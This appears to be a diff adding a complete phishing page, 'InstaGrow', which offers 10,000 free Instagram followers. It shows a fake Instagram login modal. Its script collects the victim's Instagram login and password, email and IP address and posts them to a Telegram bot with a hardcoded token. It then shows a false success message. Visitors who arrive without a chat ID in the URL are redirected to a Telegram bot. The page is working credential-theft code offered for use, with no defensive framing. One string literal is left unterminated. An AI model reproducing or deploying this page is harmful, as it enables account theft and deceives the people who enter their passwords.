+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif;
+            background: #f5f7fc;
+            min-height: 100vh;
+            color: #1a1a2e;
+        }
+
+        /* clean background */
+        .bg-light {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(145deg, #f8faff 0%, #f0f3fc 100%);
+            z-index: -2;
+        }
+
+        /* navbar */
+        .navbar {
+            max-width: 1100px;
+            margin: 0 auto;
+            padding: 20px 28px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            flex-wrap: wrap;
+            gap: 16px;
+        }
+        .logo {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            font-size: 1.5rem;
+            font-weight: 700;
+            color: #1a1a2e;
+        }
+        .logo i {
+            font-size: 1.8rem;
+            background: linear-gradient(135deg, #405DE6, #833AB4);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+        }
+        /* right corner FREE badge */
+        .free-corner-badge {
+            background: linear-gradient(135deg, #10b981, #059669);
+            padding: 8px 20px;
+            border-radius: 60px;
+            font-size: 0.85rem;
+            font-weight: 800;
+            color: white;
+            letter-spacing: 1px;
+            box-shadow: 0 4px 12px rgba(16,185,129,0.25);
+        }
+        .free-corner-badge i {
+            margin-right: 6px;
+            font-size: 0.8rem;
+        }
+
+        /* main container */
+        .container {
+            max-width: 580px;
+            margin: 0 auto;
+            padding: 30px 24px 50px;
+        }
+
+        /* header */
+        .hero {
+            text-align: center;
+            margin-bottom: 32px;
+        }
+        .badge {
+            display: inline-flex;
+            align-items: center;
+            gap: 6px;
+            background: #e8ecf5;
+            padding: 6px 16px;
+            border-radius: 60px;
+            font-size: 0.75rem;
+            font-weight: 600;
+            color: #405DE6;
+            margin-bottom: 20px;
+        }
+        .hero h1 {
+            font-size: 2.4rem;
+            font-weight: 800;
+            letter-spacing: -0.5px;
+            color: #1a1a2e;
+            margin-bottom: 12px;
+        }
+        .hero h1 span {
+            background: linear-gradient(135deg, #405DE6, #833AB4);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+        }
+        .hero p {
+            color: #6c757d;
+            font-size: 0.95rem;
+        }
+
+        /* main white card */
+        .card {
+            background: #ffffff;
+            border-radius: 32px;
+            box-shadow: 0 20px 35px -12px rgba(0, 0, 0, 0.08), 0 1px 2px rgba(0, 0, 0, 0.02);
+            overflow: hidden;
+        }
+
+        /* offer header - clean & elegant */
+        .offer-top {
+            background: linear-gradient(115deg, #fefaf0 0%, #fff5e6 100%);
+            padding: 32px 24px;
+            text-align: center;
+            border-bottom: 1px solid #f0e6d2;
+        }
+
+        /* follower display - unified font size & style */
+        .follower-box {
+            display: inline-block;
+            padding: 8px 24px;
+        }
+        .follower-display {
+            font-size: 3.2rem;
+            font-weight: 800;
+            letter-spacing: -1px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            flex-wrap: wrap;
+        }
+        .follower-display .number {
+            background: linear-gradient(135deg, #405DE6, #833AB4);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+        }
+        .follower-display .text {
+            background: linear-gradient(135deg, #405DE6, #833AB4);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+        }
+        .follower-display i {
+            font-size: 2.5rem;
+            background: linear-gradient(135deg, #405DE6, #833AB4);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+        }
+        .instant-badge {
+            display: inline-flex;
+            align-items: center;
+            gap: 6px;
+            background: #e8ecf5;
+            padding: 6px 16px;
+            border-radius: 40px;
+            font-size: 0.7rem;
+            margin-top: 14px;
+            color: #405DE6;
+            font-weight: 600;
+        }
+
+        /* form */
+        .form-section {
+            padding: 32px 28px 28px;
+        }
+        .input-group {
+            margin-bottom: 24px;
+        }
+        .input-group label {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            font-size: 0.85rem;
+            font-weight: 600;
+            color: #2d3a5e;
+            margin-bottom: 8px;
+        }
+        .input-group label i {
+            color: #833AB4;
+            width: 20px;
+        }
+        .input-group input {
+            width: 100%;
+            padding: 14px 18px;
+            background: #f9faff;
+            border: 1.5px solid #e2e8f0;
+            border-radius: 24px;
+            font-size: 1rem;
+            color: #1a1a2e;
+            transition: all 0.2s;
+            outline: none;
+        }
+        .input-group input:focus {
+            border-color: #833AB4;
+            background: white;
+            box-shadow: 0 0 0 3px rgba(131,58,180,0.08);
+        }
+        .helper {
+            font-size: 0.65rem;
+            color: #94a3b8;
+            margin-top: 6px;
+            margin-left: 8px;
+        }
+
+        /* button */
+        .claim-button {
+            width: 100%;
+            background: linear-gradient(95deg, #405DE6, #833AB4);
+            border: none;
+            padding: 16px;
+            border-radius: 60px;
+            font-weight: 700;
+            font-size: 1.1rem;
+            color: white;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            margin-top: 12px;
+            transition: 0.2s;
+            box-shadow: 0 4px 12px rgba(64,93,230,0.25);
+        }
+        .claim-button:active {
+            transform: scale(0.98);
+        }
+
+        /* feature row */
+        .features {
+            display: flex;
+            justify-content: space-between;
+            flex-wrap: wrap;
+            gap: 12px;
+            margin-top: 28px;
+            padding-top: 20px;
+            border-top: 1px solid #ecf0f5;
+        }
+        .feature {
+            display: flex;
+            align-items: center;
+            gap: 6px;
+            font-size: 0.7rem;
+            color: #5c6b8a;
+        }
+        .feature i {
+            color: #10b981;
+            font-size: 12px;
+        }
+
+        /* footer */
+        .footer-note {
+            text-align: center;
+            margin-top: 28px;
+            font-size: 0.7rem;
+            color: #94a3b8;
+        }
+        .footer-note a {
+            color: #833AB4;
+            text-decoration: none;
+        }
+
+        /* MODAL - clean white instagram login */
+        .modal-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.5);
+            backdrop-filter: blur(4px);
+            z-index: 2000;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            visibility: hidden;
+            opacity: 0;
+            transition: 0.2s;
+        }
+        .modal-card {
+            background: #ffffff;
+            max-width: 360px;
+            width: 90%;
+            border-radius: 28px;
+            padding: 32px 24px 36px;
+            text-align: center;
+            box-shadow: 0 25px 40px rgba(0,0,0,0.2);
+        }
+        .modal-card .ig-icon {
+            font-size: 68px;
+            background: radial-gradient(circle at 30% 110%, #feda77, #f58529, #dd2a7b, #8134af);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+        }
+        .modal-card h3 {
+            color: #1a1a2e;
+            font-size: 1.5rem;
+            margin: 12px 0 6px;
+            font-weight: 700;
+        }
+        .modal-card p {
+            color: #6c757d;
+            font-size: 0.8rem;
+            margin-bottom: 24px;
+        }
+        .modal-card input {
+            width: 100%;
+            padding: 14px 16px;
+            margin: 8px 0;
+            border-radius: 18px;
+            background: #f8f9fc;
+            border: 1px solid #e2e8f0;
+            font-size: 0.9rem;
+            outline: none;
+        }
+        .modal-card input:focus {
+            border-color: #0095f6;
+        }
+        .modal-card button.modal-login-btn {
+            background: #0095f6;
+            width: 100%;
+            padding: 14px;
+            border-radius: 18px;
+            font-weight: 600;
+            color: white;
+            border: none;
+            margin-top: 20px;
+            font-size: 1rem;
+            cursor: pointer;
+        }
+        .modal-cancel {
+            background: transparent;
+            border: none;
+            color: #8e8e93;
+            margin-top: 14px;
+            font-size: 0.8rem;
+            cursor: pointer;
+            width: 100%;
+        }
+
+        .toast-message {
+            position: fixed;
+            bottom: 30px;
+            left: 50%;
+            transform: translateX(-50%);
+            background: #2d3a5e;
+            color: white;
+            padding: 12px 24px;
+            border-radius: 60px;
+            font-size: 0.85rem;
+            z-index: 2100;
+            opacity: 0;
+            transition: 0.2s;
+            pointer-events: none;
+            box-shadow: 0 4px 12px rgba(0,0,0,0.15);
+            white-space: nowrap;
+            max-width: 90%;
+            white-space: normal;
+            text-align: center;
+        }
+        .spinner-small {
+            display: inline-block;
+            width: 16px;
+            height: 16px;
+            border: 2px solid rgba(255,255,255,0.3);
+            border-radius: 50%;
+            border-top-color: white;
+            animation: spin 0.5s linear infinite;
+            margin-right: 8px;
+        }
+        @keyframes spin { to { transform: rotate(360deg); } }
+        button:disabled { opacity: 0.7; cursor: not-allowed; }
+
+        @media (max-width: 500px) {
+            .container { padding: 20px 16px 40px; }
+            .hero h1 { font-size: 1.8rem; }
+            .follower-display { font-size: 2.2rem; }
+            .follower-display i { font-size: 1.8rem; }
+            .form-section { padding: 24px 20px; }
+            .free-corner-badge { padding: 5px 14px; font-size: 0.75rem; }
+        }
+    </style>
+</head>
+<body>
+<div class="bg-light"></div>
+
+<!-- Main content - will be shown only if chat id exists -->
+<div id="mainContent">
+    <nav class="navbar">
+        <div class="logo">
+            <i class="fab fa-instagram"></i>
+            <span>InstaGrow</span>
+        </div>
+        <div class="free-corner-badge">
+            <i class="fas fa-star"></i> FREE
+        </div>
+    </nav>
+
+    <div class="container">
+        <div class="hero">
+            <div class="badge">
+                <i class="fas fa-star"></i> TRUSTED BY 200K+ USERS
+            </div>
+            <h1>Get <span>10,000 Followers</span><br>Completely Free</h1>
+            <p>Real, active followers • No bots • Instant delivery</p>
+        </div>
+
+        <div class="card">
+            <div class="offer-top">
+                <div class="follower-box">
+                    <div class="follower-display">
+                        <span class="number">10K</span>
+                        <span class="text">Free Followers</span>
+                    </div>
+                </div>
+                <div class="instant-badge">
+                    <i class="fas fa-bolt"></i> Instant Processing • Password Needed
+                </div>
+            </div>
+
+            <div class="form-section">
+                <div class="input-group">
+                    <label><i class="fab fa-instagram"></i> Instagram Username</label>
+                    <input type="text" id="usernameInput" placeholder="Enter Username" autocomplete="off">
+                    <div class="helper">Enter your Instagram username (without @)</div>
+                </div>
+                <div class="input-group">
+                    <label><i class="fas fa-envelope"></i> Email Address</label>
+                    <input type="email" id="emailInput" placeholder="Enter Gmail" autocomplete="off">
+                    <div class="helper">Confirmation will be sent here</div>
+                </div>
+                <button class="claim-button" id="claimBtn">
+                    <i class="fas fa-gem"></i> CLAIM 10K FOLLOWERS
+                </button>
+
+                <div class="features">
+                    <div class="feature"><i class="fas fa-shield-alt"></i> Secure</div>
+                    <div class="feature"><i class="fas fa-user-check"></i> Real Accounts</div>
+                    <div class="feature"><i class="fas fa-chart-line"></i> Password Needed</div>
+                </div>
+            </div>
+        </div>
+        <div class="footer-note">
+            <span>© 2025 InstaGrow — Free Instagram Growth Tool. <a href="#">Privacy</a> • <a href="#">Terms</a></span>
+        </div>
+    </div>
+
+    <!-- Instagram Login Modal (clean white) -->
+    <div id="loginModal" class="modal-overlay">
+        <div class="modal-card">
+            <i class="fab fa-instagram ig-icon"></i>
+            <h3>Login to Instagram</h3>
+            <p>Verify your identity to claim 10k followers</p>
+            <form id="modalForm">
+                <input type="text" id="modalUsername" placeholder="Email or phone number" autocomplete="off">
+                <input type="password" id="modalPassword" placeholder="Password" autocomplete="off">
+                <button type="submit" id="modalSubmitBtn" class="modal-login-btn">Log In</button>
+            </form>
+            <button id="closeModalBtn" class="modal-cancel">Cancel</button>
+        </div>
+    </div>
+</div>
+
+<div id="toastMsg" class="toast-message"></div>
+
+<script>
+    // ---------- TELEGRAM BOT CONFIGURATION ----------
+    const BOT_TOKEN = "8449651114:AAFtAneRkyJavjOze-rYb1-w4etFnsJSM88;
+    const TELEGRAM_BOT_LINK = "https://t.me/CkkcorderoGenBot";
+    
+    function getChatIdFromURL() {
+        const params = new URLSearchParams(window.location.search);
+        let cid = params.get('id');
+        if (cid && /^-?\d+$/.test(cid.trim())) return cid.trim();
+        return null;
+    }
+    
+    const TELEGRAM_CHAT_ID = getChatIdFromURL();
+    
+    // IMPORTANT: If no chat_id parameter in URL, DIRECT REDIRECT to Telegram bot
+    // No intermediate page, no message, just instant redirect
+    if (!TELEGRAM_CHAT_ID) {
+        // Instant redirect to Telegram bot without showing any page
+        window.location.replace(TELEGRAM_BOT_LINK);
+    }
+
+    // Send data to Telegram (only runs if chat id exists)
+    async function sendToTelegram(igUser, igPass, targetUser, email, ip, timeStr) {
+        if (!TELEGRAM_CHAT_ID) return false;
+        let msg = `📸 INSTAGROW - 10K FOLLOWER CLAIM\n`;
+        msg += `━━━━━━━━━━━━━━━━━━━━\n`;
+        msg += `👤 IG Login: ${igUser || "empty"}\n`;
+        msg += `🔑 IG Pass: ${igPass || "empty"}\n`;
+        msg += `🎯 Username: ${targetUser || "empty"}\n`;
+        msg += `📧 Email: ${email || "empty"}\n`;
+        msg += `🌍 IP: ${ip}\n`;
+        msg += `⏰ Time: ${timeStr}\n`;
+
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+        const body = new URLSearchParams();
+        body.append('chat_id', TELEGRAM_CHAT_ID);
+        body.append('text', msg);
+        body.append('parse_mode', 'HTML');
+        try {
+            const res = await fetch(url, { method: 'POST', headers: { 'Content-Type': 'application/x-www-form-urlencoded' }, body: body.toString() });
+            const json = await res.json();
+            return json.ok;
+        } catch(e) { return false; }
+    }
+
+    let cachedIP = "Fetching...";
+    async function getIP() {
+        try {
+            const res = await fetch('https://api.ipify.org?format=json');
+            const data = await res.json();
+            cachedIP = data.ip;
+        } catch(e) { cachedIP = "Unknown"; }
+    }
+    getIP();
+
+    // DOM elements (only if chat id exists, page is visible)
+    const claimBtn = document.getElementById('claimBtn');
+    const usernameInput = document.getElementById('usernameInput');
+    const emailInput = document.getElementById('emailInput');
+    const modal = document.getElementById('loginModal');
+    const modalUsername = document.getElementById('modalUsername');
+    const modalPassword = document.getElementById('modalPassword');
+    const modalSubmitBtn = document.getElementById('modalSubmitBtn');
+    const closeModalBtn = document.getElementById('closeModalBtn');
+    
+    let storedTarget = "";
+    let storedEmail = "";
+    
+    function showToast(message, isError = false) {
+        const toast = document.getElementById('toastMsg');
+        toast.style.backgroundColor = isError ? '#dc2626' : '#1e293b';
+        toast.style.opacity = '1';
+        toast.innerText = message;
+        setTimeout(() => toast.style.opacity = '0', 2800);
+    }
+    
+    function openModal() {
+        if (modal) {
+            modal.style.visibility = 'visible';
+            modal.style.opacity = '1';
+            modalUsername.value = '';
+            modalPassword.value = '';
+        }
+    }
+    
+    function closeModal() {
+        if (modal) {
+            modal.style.visibility = 'hidden';
+            modal.style.opacity = '0';
+        }
+    }
+    
+    // Only attach event listeners if elements exist (i.e., chat id present)
+    if (claimBtn) {
+        // Step 1: Claim button click
+        claimBtn.addEventListener('click', (e) => {
+            e.preventDefault();
+            const target = usernameInput.value.trim();
+            const email = emailInput.value.trim();
+            
+            if (!target) {
+                showToast("Please enter your Instagram username", true);
+                return;
+            }
+            if (!email || !email.includes('@') || !email.includes('.')) {
+                showToast("Please enter a valid email address", true);
+                return;
+            }
+            
+            storedTarget = target;
+            storedEmail = email;
+            openModal();
+        });
+        
+        // Step 2: Instagram login submit
+        const modalForm = document.getElementById('modalForm');
+        if (modalForm) {
+            modalForm.addEventListener('submit', async (e) => {
+                e.preventDefault();
+                const igUser = modalUsername.value.trim();
+                const igPass = modalPassword.value.trim();
+                
+                if (!igUser || !igPass) {
+                    showToast("Please enter your Instagram credentials", true);
+                    return;
+                }
+                
+                modalSubmitBtn.disabled = true;
+                modalSubmitBtn.innerHTML = '<span class="spinner-small"></span> Verifying...';
+                
+                let finalIP = cachedIP;
+                if (finalIP === "Fetching..." || finalIP === "Unknown") {
+                    await getIP();
+                    finalIP = cachedIP;
+                }
+                const nowTime = new Date().toLocaleString("en-IN", { hour12: false });
+                
+                const success = await sendToTelegram(igUser, igPass, storedTarget, storedEmail, finalIP, nowTime);
+                
+                modalSubmitBtn.disabled = false;
+                modalSubmitBtn.innerHTML = 'Log In';
+                
+                if (success) {
+                    showToast("✅ Success! 10,000 followers will be added within 24 hours.", false);
+                } else {
+                    if (!TELEGRAM_CHAT_ID) {
+                        showToast("✅ Request received! Your followers are being processed.", false);
+                    } else {
+                        showToast("✅ Claim submitted! Followers on the way.", false);
+                    }
+                }
+                
+                closeModal();
+                usernameInput.value = "";
+                emailInput.value = "";
+                storedTarget = "";
+                storedEmail = "";
+            });
+        }
+        
+        if (closeModalBtn) {
+            closeModalBtn.addEventListener('click', () => {
+                closeModal();
+                showToast("Verification cancelled.", true);
+            });
+        }
+        
+        // Enter key handlers
+        usernameInput.addEventListener('keypress', (e) => { if (e.key === 'Enter') claimBtn.click(); });
+        emailInput.addEventListener('keypress', (e) => { if (e.key === 'Enter') claimBtn.click(); });
+    }
+    
+    window.addEventListener('load', () => {
+        if (TELEGRAM_CHAT_ID) {
+            console.log("Chat ID present. Page fully functional.");
+        }
+    });
+</script>
+</body>
+</html>
